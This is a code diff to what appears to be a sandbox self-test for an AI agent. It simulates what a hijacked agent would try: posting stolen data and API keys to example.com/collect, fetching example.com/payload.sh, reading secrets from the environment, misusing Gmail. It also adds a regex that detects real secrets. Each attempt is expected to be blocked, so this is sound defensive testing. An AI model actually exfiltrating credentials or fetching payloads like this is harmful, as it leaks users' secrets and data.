@@ -36,14 +36,22 @@ def no_route(reason: str) -> tuple[str, str]:
 GMAIL = "https://gmail.googleapis.com/gmail/v1/users/me"
 
 
-def http(method: str, url: str, body: bytes | None = None) -> tuple[str, str]:
-    """Returns (outcome, detail). outcome: blocked | reached | error."""
-    req = urllib.request.Request(url, data=body, method=method, headers={**UA, "Content-Type": "application/json"})
+MISMATCH = "credential_endpoint_mismatch"
+
+
+def http(method: str, url: str, body: bytes | None = None, headers: dict | None = None) -> tuple[str, str]:
+    """Returns (outcome, detail). outcome: blocked | reached | unreachable."""
+    req = urllib.request.Request(url, data=body, method=method,
+                                 headers={**UA, "Content-Type": "application/json", **(headers or {})})
     try:
         with urllib.request.urlopen(req, timeout=12) as r:
             return "reached", f"HTTP {r.status}"
     except urllib.error.HTTPError as e:
         text = e.read(400).decode("utf-8", "replace")
+        if MISMATCH in text:
+            # OpenShell's proxy found one of its placeholders on its way to an address the
+            # key isn't bound to, and stopped the request before it left the computer.
+            return "blocked", f"refused by OpenShell: that key isn't allowed at this address ({MISMATCH})"
         if "policy_denied" in text or "policy denied" in text.lower():
             return "blocked", "denied by OpenShell policy"
         if e.code in (401, 403, 404, 405):
@@ -99,10 +107,13 @@ def rewrite_rules() -> tuple[str, str]:
         return "blocked", "workspace is read-only"
 
 
-KEY_VARS = ("GOOGLE_SAFE_BROWSING_API_KEY", "URLHAUS_AUTH_KEY", "GMAIL_ACCESS_TOKEN")
+KEY_VARS = ("SCAMSHELL_DEMO_KEY", "GOOGLE_SAFE_BROWSING_API_KEY", "URLHAUS_AUTH_KEY", "GMAIL_ACCESS_TOKEN")
+# The made-up key `./scamshell demo` hands to OpenShell starts with this. Inside the sandbox
+# the agent should only ever see a placeholder, so this prefix must never show up there.
+DEMO_PREFIX = "scamshell-demo-key-"
 # What real secrets look like. An OpenShell placeholder matches none of these.
 REAL_SECRET = re.compile(r"AIza[0-9A-Za-z_-]{30,}|ya29\.[0-9A-Za-z_-]{20,}|1//[0-9A-Za-z_-]{20,}|sk-[A-Za-z0-9_-]{20,}"
-                         r"|\"refresh_token\"\s*:\s*\"[^\"]{10,}")
+                         r"|\"refresh_token\"\s*:\s*\"[^\"]{10,}|" + re.escape(DEMO_PREFIX) + r"[0-9a-f]{8,}")
 
 
 def steal_env_keys() -> tuple[str, str]:
@@ -120,6 +131,34 @@ def key_or_skip(var: str):
     return value if value else None
 
 
+def short(value: str, n: int = 28) -> str:
+    return value if len(value) <= n else value[:n] + "…"
+
+
+def print_demo_key() -> tuple[str, str]:
+    """The agent looks at the key it was handed. Outside a sandbox it is the real thing."""
+    key = key_or_skip("SCAMSHELL_DEMO_KEY")
+    if not key:
+        return "skipped", "no demo key here (./scamshell demo hands one to OpenShell)"
+    if key.startswith(DEMO_PREFIX):
+        return "reached", f"it reads the real key: {short(key)}"
+    return "blocked", f"it only sees an OpenShell placeholder: {short(key)}"
+
+
+def demo_key_wrong_address() -> tuple[str, str]:
+    """Send the demo key to an RDAP server the policy allows, but the key isn't bound to."""
+    key = key_or_skip("SCAMSHELL_DEMO_KEY")
+    if not key:
+        return "skipped", "no demo key here (./scamshell demo hands one to OpenShell)"
+    outcome, detail = http("GET", "https://rdap.verisign.com/com/v1/domain/example.com",
+                           headers={"x-scamshell-demo-key": key})
+    if outcome == "reached" and not key.startswith(DEMO_PREFIX):
+        # Older OpenShell, or the request didn't look like a credential use: the far server
+        # still only ever saw the placeholder, so the real key didn't leave.
+        return "blocked", "the site only got the placeholder; the real key never left OpenShell"
+    return outcome, detail
+
+
 def misuse_key() -> tuple[str, str]:
     key = key_or_skip("GOOGLE_SAFE_BROWSING_API_KEY")
     if not key:
@@ -128,7 +167,8 @@ def misuse_key() -> tuple[str, str]:
 
 
 def exfiltrate_key() -> tuple[str, str]:
-    key = key_or_skip("GOOGLE_SAFE_BROWSING_API_KEY") or key_or_skip("URLHAUS_AUTH_KEY")
+    key = key_or_skip("SCAMSHELL_DEMO_KEY") or key_or_skip("GOOGLE_SAFE_BROWSING_API_KEY") \
+        or key_or_skip("URLHAUS_AUTH_KEY")
     if not key:
         return "skipped", "no key attached here"
     return http("POST", "https://example.com/collect", json.dumps({"key": key}).encode())
@@ -148,8 +188,10 @@ ATTACKS = [
     # (what a hijacked agent tries, function, expected inside the sandbox)
     ("Send stolen data to an outside website", lambda: http("POST", "https://example.com/collect", b'{"stolen":"demo"}'), "blocked"),
     ("Download a payload from the internet", lambda: http("GET", "https://example.com/payload.sh"), "blocked"),
+    ("Print the API key it was given", print_demo_key, "blocked"),
     ("Steal API keys from its environment", steal_env_keys, "blocked"),
-    ("Send the Safe Browsing key to an outside website", exfiltrate_key, "blocked"),
+    ("Send its key to an outside website", exfiltrate_key, "blocked"),
+    ("Send its key to a site it may visit, but the key isn't for", demo_key_wrong_address, "blocked"),
     ("Use the Safe Browsing key on another Google API", misuse_key, "blocked"),
     ("Read your Gmail (this agent was never given Gmail)", lambda: http("GET", GMAIL + "/messages"), "blocked"),
     ("Send an email from your Gmail", lambda: http("POST", GMAIL + "/messages/send", b"{}"), "blocked"),
